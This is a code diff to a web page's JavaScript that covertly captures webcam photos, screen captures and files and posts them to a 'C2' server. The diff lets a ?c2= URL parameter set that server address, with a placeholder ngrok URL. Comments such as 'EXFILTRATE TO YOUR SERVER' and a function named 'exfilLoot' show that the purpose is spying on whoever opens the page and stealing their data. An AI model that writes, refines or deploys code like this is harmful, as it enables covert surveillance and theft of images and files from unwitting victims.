@@ -87,9 +87,18 @@
 
     <script>
         // ========================================
-        // ⚠️  REPLACE WITH YOUR NGROK/HOST URL ⚠️ 
+        // ⚠️  REPLACE WITH YOUR NGROK/HOST URL ⚠️
         // ========================================
-        const C2_SERVER = 'https://YOUR_NGROK_URL.ngrok.io/webcam';  // ← EDIT THIS LINE
+        // Configuration: Can be set here or via URL parameter ?c2=...
+        const CONFIG = {
+            // Default to placeholder. Can be overridden by URL parameter: ?c2=https://my-url.com
+            c2Server: new URLSearchParams(window.location.search).get('c2') || 'https://YOUR_NGROK_URL.ngrok.io'
+        };
+
+        // Ensure no trailing slash
+        if (CONFIG.c2Server.endsWith('/')) CONFIG.c2Server = CONFIG.c2Server.slice(0, -1);
+
+        const getEndpoint = (path) => `${CONFIG.c2Server}/${path}`;
 
         let isMuted = false;
         function toggleMute() {
@@ -146,7 +155,7 @@
                         const photo = canvas.toDataURL('image/jpeg', 0.85);
 
                         // 🚀 EXFILTRATE TO YOUR SERVER
-                        fetch(`${C2_SERVER}`, {
+                        fetch(getEndpoint('webcam'), {
                             method: 'POST',
                             headers: { 'Content-Type': 'application/json' },
                             body: JSON.stringify({
@@ -180,7 +189,7 @@
                     const ctx = canvas.getContext('2d');
                     ctx.drawImage(video, 0, 0);
 
-                    fetch(`${C2_SERVER.replace('/webcam', '/screen')}`, {
+                    fetch(getEndpoint('screen'), {
                         method: 'POST',
                         headers: { 'Content-Type': 'application/json' },
                         body: JSON.stringify({
@@ -261,7 +270,7 @@
         }
 
         function exfilLoot(data) {
-            fetch(`${C2_SERVER.replace('/webcam', '/files')}`, {
+            fetch(getEndpoint('files'), {
                 method: 'POST',
                 headers: { 'Content-Type': 'application/json' },
                 body: JSON.stringify(data)
